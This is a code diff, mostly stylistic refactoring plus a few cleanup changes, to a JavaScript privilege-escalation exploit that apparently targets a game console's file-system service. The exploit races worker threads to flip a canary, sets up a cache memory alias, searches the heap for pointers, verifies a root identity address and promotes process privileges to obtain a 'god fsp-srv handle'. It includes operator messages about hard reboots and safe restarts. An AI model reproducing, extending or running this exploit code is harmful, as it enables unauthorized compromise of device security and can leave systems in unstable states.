@@ -131,11 +131,13 @@ export async function run() {
                     : "Normal logging enabled.");
             },
             onStop() {
-                if (runControl.stopRequested) return;
+                if (runControl.stopRequested) {
+                    return;
+                }
+
                 runControl.stopRequested = true;
                 runControl.stopLogPromise = log(
-                    "B/cancel pressed: stop requested. The current wave, if any, will finish; " +
-                    "no further waves or attempts will launch.")
+                    "B/cancel pressed: stop requested. The current wave, if any, will finish; no further waves or attempts will launch.")
                     .catch(() => {});
             }
         });
@@ -158,13 +160,20 @@ export async function run() {
             : "Normal logging is on (controller Y enables verbose summaries).");
         await log("Using the built-in race timing schedule.");
         for (let attempt = 1; attempt <= attemptLimit; attempt++) {
-            if (runControl.stopRequested) return;
-            await log("======== ATTEMPT " + attempt + " ========");
-            if (usePreReservation) {
-                await log("Retrying with the reservation group opened before " +
-                    "candidate storage.");
+            if (runControl.stopRequested) {
+                return;
             }
-            if (runControl.stopRequested) return;
+
+            await log("======== ATTEMPT " + attempt + " ========");
+
+            if (usePreReservation) {
+                await log("Retrying with the reservation group opened before " + "candidate storage.");
+            }
+
+            if (runControl.stopRequested) {
+                return;
+            }
+
             runControl.currentAttempt = attempt;
             const result = await runTrackedAttempt(usePreReservation,
                 runControl, timingSchedule);
@@ -181,6 +190,7 @@ export async function run() {
                 if (result.promotionRestored && result.safeToRetry) {
                     await log("Attempt complete.");
                 }
+
                 await logSafeRestartStatus(result);
                 return;
             }
@@ -193,6 +203,7 @@ export async function run() {
                 (result.retryWithPreReservation &&
                     !preReservationFallbackUsed &&
                     attempt < MAX_TOTAL_ATTEMPTS);
+
             if (result.nextTimingSchedule && anotherAttemptWillRun) {
                 timingSchedule = {
                     roleDelays: result.nextTimingSchedule.roleDelays.slice(),
@@ -210,22 +221,20 @@ export async function run() {
                 attempt < MAX_TOTAL_ATTEMPTS) {
                 preReservationFallbackUsed = true;
                 usePreReservation = true;
+
                 if (attempt === attemptLimit &&
                     attempt < MAX_TOTAL_ATTEMPTS) {
                     attemptLimit = attempt + 1;
-                    await log("Adding one attempt to test the alternate " +
-                        "candidate allocation order.");
+                    await log("Adding one attempt to test the alternate " + "candidate allocation order.");
                 }
-                await log("Cleanup was verified. The next attempt will open " +
-                    "the reservation group before candidate storage.");
+
+                await log("Cleanup was verified. The next attempt will open " + "the reservation group before candidate storage.");
             } else if (result.retryWithPreReservation &&
                 !preReservationFallbackUsed) {
-                await log("The hard attempt limit was reached; the alternate " +
-                    "candidate allocation order was not tested.");
+                await log("The hard attempt limit was reached; the alternate " + "candidate allocation order was not tested.");
             } else if (usePreReservation && result.preReservationTested) {
                 usePreReservation = false;
-                await log("The reservation-first candidate attempt finished; " +
-                    "later attempts will use the default order.");
+                await log("The reservation-first candidate attempt finished; " + "later attempts will use the default order.");
             }
 
             if (attempt === attemptLimit) {
@@ -256,14 +265,17 @@ export async function run() {
         await waitMs(0);
         try {
             await runControl.verbosityLogPromise;
-            if (runControl.stopRequested)
+
+            if (runControl.stopRequested) {
                 await runControl.stopLogPromise;
+            }
         } finally {
             inputControls?.clearRunActions?.();
             inputControls?.dispose?.();
             setVerboseLogging(previousVerboseLogging);
             try {
                 let finalSummary = null;
+
                 if (experimentMode) {
                     finalSummary = formatCanaryFlipSummary(
                         qualifiedCanaryFlipsTotal, positiveAttemptsTotal);
@@ -276,43 +288,50 @@ export async function run() {
                 try {
                     await log("Could not display deferred wave logs: " +
                         String(error?.message || error));
-                } catch (logError) {}
+                } catch {}
             }
         }
     }
 }
+
+
+
+
+
+
 
 async function logSafeRestartStatus(result) {
     if (!result?.safeToRetry) {
         return;
     }
 
-    await log("STATE IS SAFE TO RESTART - Relaunch the game normally; " +
-        "no hard reboot needed.");
+    await log("STATE IS SAFE TO RESTART - Relaunch the game normally; " + "no hard reboot needed.");
 }
 
 function formatCanaryFlipSummary(qualifiedFlips, positiveWaves) {
     // Controls are excluded, and only flips passing every canary gate count.
     if (!positiveWaves) {
-        return "CANARY FLIP SUMMARY: flips=0 non-flips=0 rate=n/a " +
-            "(no positive waves).";
+        return "CANARY FLIP SUMMARY: flips=0 non-flips=0 rate=n/a (no positive waves).";
     }
 
     const nonFlips = positiveWaves - qualifiedFlips;
     const rate = (100 * qualifiedFlips / positiveWaves).toFixed(1);
-    return "CANARY FLIP SUMMARY: flips=" + qualifiedFlips +
-        " non-flips=" + nonFlips + " rate=" + rate + "% (" +
+    return "CANARY FLIP SUMMARY: flips=" + qualifiedFlips + " non-flips=" + nonFlips + " rate=" + rate + "% (" +
         qualifiedFlips + "/" + positiveWaves + " positive waves).";
 }
 
 async function beginCleanupLog(attemptState) {
-    if (attemptState.cleanupLogStarted) return;
+    if (attemptState.cleanupLogStarted) {
+        return;
+    }
+
     attemptState.cleanupLogStarted = true;
     await log("Cleaning up...");
 }
 
 async function flushDeferredWaveLogLines(lines, finalSummary = null) {
     const hasWaveLines = Array.isArray(lines) && lines.length > 0;
+
     if (!hasWaveLines && !finalSummary) {
         return;
     }
@@ -329,17 +348,25 @@ async function flushDeferredWaveLogLines(lines, finalSummary = null) {
     if (finalSummary) {
         void log(finalSummary);
     }
+
     await log("Log display done");
 }
 
 function reportAddressProgress(message) {
-    if (typeof message !== "string") return Promise.resolve();
+    if (typeof message !== "string") {
+        return Promise.resolve();
+    }
 
     const concisePrefix = "ADDRESS_SCAN:";
-    if (message.startsWith(concisePrefix))
+
+    if (message.startsWith(concisePrefix)) {
         return log(message.slice(concisePrefix.length).trim());
-    if (message.startsWith("FSP root capture and scan in progress:"))
+    }
+
+    if (message.startsWith("FSP root capture and scan in progress:")) {
         return log("FSP root identity scan is halfway complete.");
+    }
+
     return Promise.resolve();
 }
 
@@ -388,6 +415,7 @@ async function runTrackedAttempt(usePreReservation = false,
     };
 
     const tracker = beginAllocationTracking();
+
     if (!tracker) {
         await log("Could not start an attempt. Stopping.");
         return attemptState;
@@ -402,8 +430,7 @@ async function runTrackedAttempt(usePreReservation = false,
         const errorName = error?.name && error.name !== "Error"
             ? error.name + ": " : "";
         executionError = errorName + String(error?.message || error);
-        await log("Attempt failed: " + executionError +
-            "; checking cleanup.");
+        await log("Attempt failed: " + executionError + "; checking cleanup.");
         await verboseLog("Attempt error: " + executionError);
     } finally {
         try {
@@ -460,22 +487,16 @@ async function runTrackedAttempt(usePreReservation = false,
             : "Promotion complete, but cleanup incomplete.\nPID fields remain promoted.");
     } else if (attemptState.safeToRetry) {
         await log("STATE IS SAFE - continuing.");
-    } else if (!attemptState.retainedEndpointActive &&
-        attemptState.cacheRetirementVerified &&
-        attemptState.workerStateSafe &&
-        attemptState.workersQuiesced &&
-        !executionError) {
+    } else if (isSafeToRestartAfterFailure(attemptState, executionError)) {
         // The cache readback is a separate requirement: a clean entry avoids
         // the dirty-flush hazard, but does not prove a fresh storage handle
         // can no longer observe the alias.
-        await log("STATE IS SAFE TO RESTART - Relaunch the game normally; " +
-            "no hard reboot needed.");
+        await log("STATE IS SAFE TO RESTART - Relaunch the game normally; " + "no hard reboot needed.");
     } else if (!(attemptState.retainedEndpointActive &&
             !attemptState.cacheRetirementVerified)) {
         // No dedicated verdict fires for this ending: keep the explicit
         // unknown-state instruction instead of a vague cleanup note.
-        await log("STATE IS UNKNOWN - hard reboot now " +
-            "(hold Power for 15 seconds).");
+        await log("STATE IS UNKNOWN - hard reboot now " + "(hold Power for 15 seconds).");
     }
 
     // The promotion-retained path keeps the endpoint on purpose, so an
@@ -487,8 +508,9 @@ async function runTrackedAttempt(usePreReservation = false,
             "Retained endpoint is active and cache retirement failed."));
     }
 
-    if (executionError)
+    if (executionError) {
         await verboseLog("Attempt ended after an error; retry checks are incomplete.");
+    }
 
     const completedWithCleanSession = Boolean(
         !executionError &&
@@ -497,11 +519,11 @@ async function runTrackedAttempt(usePreReservation = false,
         attemptState.lightCleanupVerified &&
         attemptState.holeCleanupVerified &&
         trackingEnded);
+
     if (completedWithCleanSession) {
         await clearVisualLog();
         await log("You just Civ Sevened your machine, congrats");
-        await log("Cleanup verified: the god fsp-srv handle and its " +
-            "storage remain.");
+        await log("Cleanup verified: the god fsp-srv handle and its " + "storage remain.");
     }
 
     return attemptState;
@@ -515,6 +537,7 @@ async function runTrackedAttempt(usePreReservation = false,
 async function runPayload(attemptState, runControl = null,
     timingSchedule = null) {
     const config = createFspIdentityConfig();
+
     if (timingSchedule &&
         timingSchedule.roleDelays?.length === config.roleDelays.length &&
         timingSchedule.guardDelays?.length === config.guardDelays.length) {
@@ -523,6 +546,7 @@ async function runPayload(attemptState, runControl = null,
         config.guardDelays.splice(0, config.guardDelays.length,
             ...timingSchedule.guardDelays);
     }
+
     const helpers = createFspIdentityHelpers({
         optimizeRootCandidateScan: true,
         collectRootScanTiming: true
@@ -539,14 +563,17 @@ async function runPayload(attemptState, runControl = null,
     await log("Preparing file-system access and save data...");
 
     const schedulingResult = await borrowRawThreadScheduling();
+
     if (!schedulingResult?.ok) {
         await log("Could not prepare worker scheduling.");
         await verboseLog(formatFailureSuffix(schedulingResult));
         return;
     }
+
     const {rawScheduling} = schedulingResult;
 
     const sessionSetup = await openFspSessions({helpers});
+
     if (!sessionSetup?.ok) {
         await log("Could not open the required file systems.");
         await verboseLog(formatFailureSuffix(sessionSetup));
@@ -578,6 +605,7 @@ async function runPayload(attemptState, runControl = null,
         temporaryHandle: handles.temporaryHandle,
         handleResources: handles
     });
+
     if (!scratch?.ok) {
         await log("Could not prepare temporary save data.");
         await verboseLog(formatFailureSuffix(scratch));
@@ -618,12 +646,14 @@ async function runPayload(attemptState, runControl = null,
         savedHandle: handles.savedHandle,
         handleResources: handles
     });
+
     if (!storageSetup?.ok) {
         cleanupAttempted = true;
         await log("Could not prepare storage access.");
         await verboseLog(formatFailureSuffix(storageSetup));
         return;
     }
+
     handles = {...handles, ...storageSetup};
 
     const triggerSetup = await openTriggerHandles({
@@ -632,12 +662,14 @@ async function runPayload(attemptState, runControl = null,
         temporaryHandle: handles.temporaryHandle,
         handleResources: handles
     });
+
     if (!triggerSetup?.ok) {
         cleanupAttempted = true;
         await log("Could not prepare file handles.");
         await verboseLog(formatFailureSuffix(triggerSetup));
         return;
     }
+
     handles = {...handles, ...triggerSetup};
 
     await log("File-system access and save data are ready.");
@@ -650,10 +682,12 @@ async function runPayload(attemptState, runControl = null,
         config, SCRATCH_DIR: scratch.SCRATCH_DIR,
         canaryPath: scratch.canaryPath
     });
+
     if (!buffers?.ok) {
         await log("Could not prepare worker buffers.");
         return;
     }
+
     const renamePathBuffers = {
         fillerSource: {address: buffers.fillerBuf0, size: 16,
             expected: buffers.fillerSrc},
@@ -676,6 +710,7 @@ async function runPayload(attemptState, runControl = null,
         guardBuf1: buffers.guardBuf1,
         triggerBuf: buffers.triggerBuf
     });
+
     if (!packets?.ok) {
         await log("Could not prepare worker requests.");
         return;
@@ -689,18 +724,21 @@ async function runPayload(attemptState, runControl = null,
         savedHandle: handles.savedHandle,
         handleResources: handles
     });
+
     if (!pathPair?.ok) {
         cleanupAttempted = true;
         await log("Could not prepare auxiliary storage.");
         await verboseLog(formatFailureSuffix(pathPair));
         return;
     }
+
     handles = {...handles, ...pathPair};
 
     const cmifSetup = applyCmifContexts({
         REQ: packets.REQ, clearPkt: packets.clearPkt,
         pinPkt: packets.pinPkt, prePkt: packets.prePkt
     });
+
     if (!cmifSetup?.ok) {
         await log("Could not prepare worker requests.");
         return;
@@ -716,6 +754,7 @@ async function runPayload(attemptState, runControl = null,
         triggerBuf: buffers.triggerBuf,
         triggerHandle: handles.triggerHandle
     });
+
     if (!waveInfrastructure?.ok) {
         await log("Could not start the workers.");
         return;
@@ -768,11 +807,14 @@ async function runPayload(attemptState, runControl = null,
     attemptState.positiveWindows = control?.positiveWindows || 0;
     attemptState.qualifiedCanaryFlips =
         control?.positiveQualifiedFlips || 0;
+
     if (control?.timingAdjustment) {
         attemptState.timingAdjustment = control.timingAdjustment;
         attemptState.nextTimingSchedule = control.timingSchedule;
     }
+
     let canaryStageMessage;
+
     if (control?.stoppedByUser) {
         canaryStageMessage = "Stopped by user after the current wave; no further waves will launch.";
     } else if (control?.canaryQualified) {
@@ -798,8 +840,7 @@ async function runPayload(attemptState, runControl = null,
 
     if (!control?.ok) {
         await stopAndCleanup({
-            reason: "Canary attempt stopped before qualification; " +
-                "skipping later phases.",
+            reason: "Canary attempt stopped before qualification; " + "skipping later phases.",
             scratch, handles, helpers,
             workerStateSafe: control?.workerStateSafe === true
         });
@@ -807,12 +848,9 @@ async function runPayload(attemptState, runControl = null,
     }
 
     if (config.CANARY_BENCH_MODE && control.canaryQualified === true) {
-        await log("CANARY BENCH: qualified flip achieved; " +
-            "skipping candidate storage, alias and promotion for this " +
-            "attempt.");
+        await log("CANARY BENCH: qualified flip achieved; " + "skipping candidate storage, alias and promotion for this " + "attempt.");
         await stopAndCleanup({
-            reason: "Canary bench mode; qualified flip achieved; " +
-                "skipping candidate storage, cache alias and promotion.",
+            reason: "Canary bench mode; qualified flip achieved; " + "skipping candidate storage, cache alias and promotion.",
             scratch, handles, helpers,
             workerStateSafe: control.workerStateSafe
         });
@@ -821,8 +859,7 @@ async function runPayload(attemptState, runControl = null,
 
     if (control.canaryQualified !== true) {
         await stopAndCleanup({
-            reason: "Canary did not flip; skipping candidate storage, " +
-                "cache alias, heap scan, address qualification and promotion.",
+            reason: "Canary did not flip; skipping candidate storage, " + "cache alias, heap scan, address qualification and promotion.",
             scratch, handles, helpers,
             workerStateSafe: control.workerStateSafe
         });
@@ -852,17 +889,15 @@ async function runPayload(attemptState, runControl = null,
     } else {
         await log("Candidate storage is unavailable.");
     }
+
     await verboseLog("Candidate storage: " +
         (candidateSetup?.failureReason || "verified"));
 
     handles = {...handles, candidateHandle: candidateSetup?.candidateHandle || 0};
 
-    if (!candidateSetup?.ok || candidateSetup.canaryQualified !== true ||
-        !candidateSetup.candidateHandle || !candidateSetup.primeHex ||
-        candidateSetup.failureReason) {
+    if (isCandidateStorageSetupUnqualified(candidateSetup)) {
         await stopAndCleanup({
-            reason: "Candidate storage is not fully qualified; " +
-                "skipping cache alias and later phases.",
+            reason: "Candidate storage is not fully qualified; " + "skipping cache alias and later phases.",
             scratch, handles, helpers,
             workerStateSafe: control.workerStateSafe
         });
@@ -877,8 +912,7 @@ async function runPayload(attemptState, runControl = null,
         ? aliasHeapCounter5 - heapBaseline[5] : null;
     await log("Heap before memory alias: counter5=" +
         (aliasHeapCounter5 !== null
-            ? "0x" + aliasHeapCounter5.toString(16) : "unavailable") +
-        "; delta-vs-attempt-start=" +
+            ? "0x" + aliasHeapCounter5.toString(16) : "unavailable") + "; delta-vs-attempt-start=" +
         (aliasHeapDelta === null ? "unavailable" :
             (aliasHeapDelta < 0 ? "-0x" + (-aliasHeapDelta).toString(16)
                 : "+0x" + aliasHeapDelta.toString(16))));
@@ -934,7 +968,7 @@ async function runPayload(attemptState, runControl = null,
             ? "Memory alias installation is incomplete."
             : "Memory alias could not be installed.");
     await verboseLog(formatAliasResult(alias) +
-        formatAliasTiming(alias, aliasElapsedMs));
+        formatAliasTiming(aliasElapsedMs));
 
     const analysisResources = {
         config, REQ: packets.REQ,
@@ -984,8 +1018,7 @@ async function runPayload(attemptState, runControl = null,
     if (alias?.stoppedByUser || runControl?.stopRequested) {
         attemptState.stoppedByUser = true;
         await stopAndCleanup({
-            reason: "Stopped by user during memory alias after the current wave; " +
-                "remaining copy steps were skipped.",
+            reason: "Stopped by user during memory alias after the current wave; " + "remaining copy steps were skipped.",
             scratch, handles, helpers, addressCopy,
             candidateCacheNeedsRetirement:
                 Boolean(alias?.candidateCacheNeedsRetirement),
@@ -1008,15 +1041,15 @@ async function runPayload(attemptState, runControl = null,
                 ? " · " + aliasReadback.detail : ""));
 
         if (aliasReadback.state !== "aliased") {
-            await log("Cache alias readback is " + aliasReadback.state +
-                "; memory search is skipped.");
+            await log("Cache alias readback is " + aliasReadback.state + "; memory search is skipped.");
+
             if (aliasReadback.state === "original" &&
                 !attemptState.usePreReservation) {
                 attemptState.retryWithPreReservation = true;
             }
+
             await stopAndCleanup({
-                reason: "Cache copy waves completed, but candidate readback " +
-                    "did not confirm the alias.",
+                reason: "Cache copy waves completed, but candidate readback " + "did not confirm the alias.",
                 scratch, handles, helpers, addressCopy,
                 candidateCacheNeedsRetirement:
                     Boolean(alias?.candidateCacheNeedsRetirement),
@@ -1028,8 +1061,7 @@ async function runPayload(attemptState, runControl = null,
 
     if (!alias?.ok || !alias.aliasInstalled) {
         await stopAndCleanup({
-            reason: "Cache alias installation was incomplete; " +
-                "skipping memory search and address qualification.",
+            reason: "Cache alias installation was incomplete; " + "skipping memory search and address qualification.",
             scratch, handles, helpers, addressCopy,
             candidateCacheNeedsRetirement:
                 Boolean(alias?.candidateCacheNeedsRetirement),
@@ -1052,8 +1084,7 @@ async function runPayload(attemptState, runControl = null,
     if (!releaseSetup?.ok) {
         await log("Could not prepare memory search.");
         await stopAndCleanup({
-            reason: "Neighbor storage setup failed; " +
-                "skipping heap and address scans.",
+            reason: "Neighbor storage setup failed; " + "skipping heap and address scans.",
             scratch, handles, helpers, addressCopy,
             candidateCacheNeedsRetirement:
                 Boolean(alias.candidateCacheNeedsRetirement),
@@ -1073,8 +1104,7 @@ async function runPayload(attemptState, runControl = null,
     } else {
         await log("Memory search is unavailable.");
         await stopAndCleanup({
-            reason: "Neighbor scan is ineligible; skipping heap snapshot, " +
-                "pointer search, address qualification and promotion.",
+            reason: "Neighbor scan is ineligible; skipping heap snapshot, " + "pointer search, address qualification and promotion.",
             scratch, handles, helpers, addressCopy,
             candidateCacheNeedsRetirement:
                 Boolean(alias.candidateCacheNeedsRetirement),
@@ -1107,12 +1137,13 @@ async function runPayload(attemptState, runControl = null,
                 formatCode(baseline?.readError) + "; prefixMatched=" +
                 Boolean(baseline?.prefixMatches) + "; dataBytes=" +
                 (baseline?.prevEnd || 0) + ").");
+
             if (!attemptState.usePreReservation) {
                 attemptState.retryWithPreReservation = true;
             }
+
             await stopAndCleanup({
-                reason: "The memory snapshot did not pass its readback checks; " +
-                    "skipping the memory scan.",
+                reason: "The memory snapshot did not pass its readback checks; " + "skipping the memory scan.",
                 scratch, handles, helpers, addressCopy,
                 candidateCacheNeedsRetirement:
                     Boolean(alias.candidateCacheNeedsRetirement),
@@ -1137,18 +1168,15 @@ async function runPayload(attemptState, runControl = null,
             await log("Memory search skipped because the snapshot was not verified.");
         } else if (release.pointerCandidates.length) {
             await log("Memory candidates found.");
-            await verboseLog(release.pointerCandidates.length +
-                " candidates found across " + release.releaseRounds +
+            await verboseLog(release.pointerCandidates.length + " candidates found across " + release.releaseRounds +
                 " rounds" + (release.monitoringRounds
-                    ? " + " + release.monitoringRounds + " monitor" : "") +
-                " (changed links=" + release.totalChangedLinks +").");
+                    ? " + " + release.monitoringRounds + " monitor" : "") + " (changed links=" + release.totalChangedLinks +").");
         } else {
             await log("No memory candidates were found.");
             await verboseLog("Memory search details: rounds=" +
                 release.releaseRounds +
                 (release.monitoringRounds
-                    ? " + " + release.monitoringRounds + " monitor" : "") +
-                "; changed links=" +
+                    ? " + " + release.monitoringRounds + " monitor" : "") + "; changed links=" +
                 release.totalChangedLinks + "; stopped=" +
                 (release.stopReason || "no") + "; read error=" +
                 (release.readError == null ? "none" : formatCode(release.readError)) + ".");
@@ -1173,8 +1201,7 @@ async function runPayload(attemptState, runControl = null,
 
     if (!release.pointerCandidates?.length) {
         await stopAndCleanup({
-            reason: "No qualified pointer candidates; " +
-                "skipping address qualification and promotion.",
+            reason: "No qualified pointer candidates; " + "skipping address qualification and promotion.",
             scratch, handles, helpers, addressCopy,
             candidateCacheNeedsRetirement:
                 Boolean(alias.candidateCacheNeedsRetirement),
@@ -1210,29 +1237,48 @@ async function runPayload(attemptState, runControl = null,
         address?.ok && address.addressReadVerified &&
         address.rootStageVerified && address.verifiedIdentityTargets &&
         address.addressPlan && address.domainSession);
+
     if (addressReadyForPromotion) {
         await log("MEMORY ADDRESS VERIFIED");
     } else {
         const missingChecks = [];
-        if (!address?.ok) missingChecks.push("qualification result");
-        if (!address?.addressReadVerified) missingChecks.push("address read");
-        if (!address?.rootStageVerified) missingChecks.push("root identity");
-        if (!address?.verifiedIdentityTargets)
+
+        if (!address?.ok) {
+            missingChecks.push("qualification result");
+        }
+
+        if (!address?.addressReadVerified) {
+            missingChecks.push("address read");
+        }
+
+        if (!address?.rootStageVerified) {
+            missingChecks.push("root identity");
+        }
+
+        if (!address?.verifiedIdentityTargets) {
             missingChecks.push("identity targets");
-        if (!address?.addressPlan) missingChecks.push("address plan");
-        if (!address?.domainSession) missingChecks.push("domain session");
+        }
+
+        if (!address?.addressPlan) {
+            missingChecks.push("address plan");
+        }
+
+        if (!address?.domainSession) {
+            missingChecks.push("domain session");
+        }
 
         const reason = address?.addressFailureReason
             ? address.addressFailureReason.replace(/-/g, " ")
             : "required checks did not pass";
         const detail = typeof address?.addressFailureDetail === "string"
             ? address.addressFailureDetail.slice(0, 160) : "";
-        await log("Memory address not ready for promotion: " + reason +
-            "; missing=" + missingChecks.join(", ") +
+        await log("Memory address not ready for promotion: " + reason + "; missing=" + missingChecks.join(", ") +
             (detail ? "; detail=" + detail : "") + ".");
     }
-    for (const message of formatAddressResults(address, addressElapsedMs))
+
+    for (const message of formatAddressResults(address, addressElapsedMs)) {
         await verboseLog(message);
+    }
 
     handles = {...handles, domainSession: address.domainSession};
     addressCopy = address?.addressCopy || addressCopy;
@@ -1240,8 +1286,7 @@ async function runPayload(attemptState, runControl = null,
     if (runControl?.stopRequested) {
         attemptState.stoppedByUser = true;
         await stopAndCleanup({
-            reason: "Stopped by user during address qualification after the " +
-                "current wave; remaining scans were skipped.",
+            reason: "Stopped by user during address qualification after the " + "current wave; remaining scans were skipped.",
             scratch, handles, helpers, addressCopy,
             candidateCacheNeedsRetirement:
                 Boolean(addressCopy?.candidateCacheNeedsRetirement),
@@ -1253,8 +1298,7 @@ async function runPayload(attemptState, runControl = null,
 
     if (!addressReadyForPromotion) {
         await stopAndCleanup({
-            reason: "Address or root identity was not fully verified; " +
-                "PID promotion was skipped.",
+            reason: "Address or root identity was not fully verified; " + "PID promotion was skipped.",
             scratch, handles, helpers, addressCopy,
             candidateCacheNeedsRetirement:
                 Boolean(addressCopy?.candidateCacheNeedsRetirement),
@@ -1310,7 +1354,6 @@ async function runPayload(attemptState, runControl = null,
             auxiliaryStorageHandle: handles.auxiliaryStorageHandle,
             candidateCacheNeedsRetirement: false,
             candidateCacheRetired: false,
-            candidateHandle: handles.candidateHandle,
             retainedEndpointActive: true,
             domainSession: handles.domainSession,
             keepDomainSessionOpen: true,
@@ -1388,7 +1431,6 @@ async function runPayload(attemptState, runControl = null,
     const cleanup = await cleanupScratchAndHandles({
         SCRATCH_DIR: scratch.SCRATCH_DIR,
         auxiliaryStorageHandle: handles.auxiliaryStorageHandle,
-        candidateHandle: handles.candidateHandle,
         candidateCacheNeedsRetirement:
             Boolean(attemptState.candidateCacheRetirementRequired ||
                 retired.addressCopy.candidateCacheNeedsRetirement),
@@ -1418,8 +1460,7 @@ async function runPayload(attemptState, runControl = null,
     } finally {
         if (!cleanupAttempted) {
             await stopAndCleanup({
-                reason: "Workflow exited before its planned cleanup; " +
-                    "attempting guarded cleanup.",
+                reason: "Workflow exited before its planned cleanup; " + "attempting guarded cleanup.",
                 scratch, handles, helpers, addressCopy,
                 candidateCacheNeedsRetirement:
                     Boolean(addressCopy?.candidateCacheNeedsRetirement),
@@ -1476,7 +1517,6 @@ async function performStopAndCleanup({
     const cleanup = await cleanupScratchAndHandles({
         SCRATCH_DIR: scratch?.SCRATCH_DIR,
         auxiliaryStorageHandle: handles?.auxiliaryStorageHandle || 0,
-        candidateHandle: retired.candidateHandle || 0,
         candidateCacheNeedsRetirement: candidateCacheNeedsRetirement ||
             Boolean(finalAddressCopy.candidateCacheNeedsRetirement),
         candidateCacheRetired: Boolean(retired.candidateCacheRetired ||
@@ -1567,8 +1607,10 @@ function readEntryTypeChecked(handle, path) {
     write32(packet + 0x18n, 7n);
 
     const transport = Number(sendIPC(handle, packet)) >>> 0;
-    if (transport !== 0)
+
+    if (transport !== 0) {
         return {transport, result: null, type: null};
+    }
 
     const reply = cmifReply(packet);
     return {
@@ -1596,20 +1638,18 @@ async function runHoleCleanupHandler(attemptState) {
         attemptState.holeCleanupVerified = false;
         attemptState.holeCleanupDeferred = true;
         attemptState.safeToRetry = false;
-        await log("Candidate cache retirement is unverified. " +
-            "Skipped /hole cleanup; hard reboot required.");
-        await verboseLog("HOLE FALLBACK: skipped before filesystem IPC; " +
-            "the fallback save handle is left untouched until reboot.");
+        await log("Candidate cache retirement is unverified. " + "Skipped /hole cleanup; hard reboot required.");
+        await verboseLog("HOLE FALLBACK: skipped before filesystem IPC; " + "the fallback save handle is left untouched until reboot.");
         return false;
     }
 
     const handle = attemptState.holeCleanupHandle;
+
     if (!handle) {
         attemptState.holeAbsentVerified = false;
         attemptState.holeCleanupVerified = false;
         await verboseLog(
-            "HOLE FALLBACK: no independent save handle; " +
-            "absence cannot be verified.");
+            "HOLE FALLBACK: no independent save handle; " + "absence cannot be verified.");
         return false;
     }
 
@@ -1624,8 +1664,7 @@ async function runHoleCleanupHandler(attemptState) {
 
     try {
         await verboseLog(
-            "HOLE FALLBACK: checking /hole on the reserved " +
-            "temporary save handle.");
+            "HOLE FALLBACK: checking /hole on the reserved " + "temporary save handle.");
 
         if (!attemptState.workersQuiesced) {
             reason = "workers-not-quiesced";
@@ -1643,29 +1682,36 @@ async function runHoleCleanupHandler(attemptState) {
             } else if (initial.result === NOT_FOUND) {
                 if (!attemptState.primaryCommitVerified) {
                     commit = ipcCommitChecked(handle);
+
                     if (commit.transport !== 0 || commit.result !== 0) {
                         reason = "recommit-failed";
                     } else {
                         verification = readEntryTypeChecked(handle, SCRATCH_DIR);
+
                         if (verification.transport !== 0 ||
-                            verification.result !== NOT_FOUND)
+                            verification.result !== NOT_FOUND) {
                             reason = "absence-verification-failed-after-recommit";
+                        }
                     }
                 } else {
                     verification = initial;
                 }
+
                 shouldVerify = !reason && Boolean(verification);
 
             } else if (initial.result === 0 && initial.type === 0) {
                 deletion = ipcDeleteDirectoryRecursivelyChecked(handle, SCRATCH_DIR);
+
                 if (deletion.transport !== 0 || deletion.result !== 0) {
                     reason = "delete-failed";
                 } else {
                     commit = ipcCommitChecked(handle);
-                    if (commit.transport !== 0 || commit.result !== 0)
+
+                    if (commit.transport !== 0 || commit.result !== 0) {
                         reason = "commit-failed";
-                    else
+                    } else {
                         shouldVerify = true;
+                    }
                 }
 
             } else if (initial.result === 0) {
@@ -1677,9 +1723,11 @@ async function runHoleCleanupHandler(attemptState) {
 
             if (shouldVerify && !verification) {
                 verification = readEntryTypeChecked(handle, SCRATCH_DIR);
+
                 if (verification.transport !== 0 ||
-                    verification.result !== NOT_FOUND)
+                    verification.result !== NOT_FOUND) {
                     reason = "absence-verification-failed";
+                }
             }
         }
     } catch (error) {
@@ -1704,19 +1752,14 @@ async function runHoleCleanupHandler(attemptState) {
         attemptState.holeAbsentVerified &&
         closeResult === 0);
 
-    if (!attemptState.cleanupVerified &&
-        attemptState.holeCleanupVerified &&
-        attemptState.primaryCleanupAttempted &&
-        attemptState.primaryHandlesClosed &&
-        attemptState.endpointRetirementVerified &&
-        attemptState.workerStateSafe) {
+    if (isFallbackHoleCleanupComplete(attemptState)) {
         attemptState.cleanupVerified = true;
         attemptState.cleanupSummary =
-            "fallback /hole cleanup verified; " +
-            "endpoint retired and all primary handles closed";
+            "fallback /hole cleanup verified; " + "endpoint retired and all primary handles closed";
     }
 
     let initialText;
+
     if (absenceVerifiedByPrimary) {
         initialText = "primary-cleanup-verified";
     } else if (initial?.transport !== 0) {
@@ -1730,6 +1773,7 @@ async function runHoleCleanupHandler(attemptState) {
     }
 
     let commitText;
+
     if (commit) {
         commitText = formatCode(commit.transport) + "/" +
             formatCode(commit.result);
@@ -1740,16 +1784,34 @@ async function runHoleCleanupHandler(attemptState) {
     }
 
     await verboseLog(
-        "HOLE FALLBACK: initial=" + initialText +
-        "; delete=" + (deletion
+        "HOLE FALLBACK: initial=" + initialText + "; delete=" + (deletion
             ? formatCode(deletion.transport) + "/" +
               formatCode(deletion.result)
-            : "not-needed") +
-        "; commit=" + commitText +
-        "; fallbackIpc=" + (absenceVerifiedByPrimary ? "skipped" : "used") +
-        "; absent=" + (attemptState.holeAbsentVerified ? "verified" : "no") +
-        "; handleClose=" + formatCode(closeResult) +
+            : "not-needed") + "; commit=" + commitText + "; fallbackIpc=" + (absenceVerifiedByPrimary ? "skipped" : "used") +
+        "; absent=" + (attemptState.holeAbsentVerified ? "verified" : "no") + "; handleClose=" + formatCode(closeResult) +
         (reason ? "; reason=" + reason : "") + ".");
 
     return attemptState.holeCleanupVerified;
+}
+
+function isSafeToRestartAfterFailure(attemptState, executionError) {
+    return !attemptState.retainedEndpointActive &&
+        attemptState.cacheRetirementVerified &&
+        attemptState.workerStateSafe &&
+        attemptState.workersQuiesced && !executionError;
+}
+
+function isCandidateStorageSetupUnqualified(candidateSetup) {
+    return !candidateSetup?.ok || candidateSetup.canaryQualified !== true ||
+        !candidateSetup.candidateHandle || !candidateSetup.primeHex ||
+        candidateSetup.failureReason;
+}
+
+function isFallbackHoleCleanupComplete(attemptState) {
+    return !attemptState.cleanupVerified &&
+        attemptState.holeCleanupVerified &&
+        attemptState.primaryCleanupAttempted &&
+        attemptState.primaryHandlesClosed &&
+        attemptState.endpointRetirementVerified &&
+        attemptState.workerStateSafe;
 }
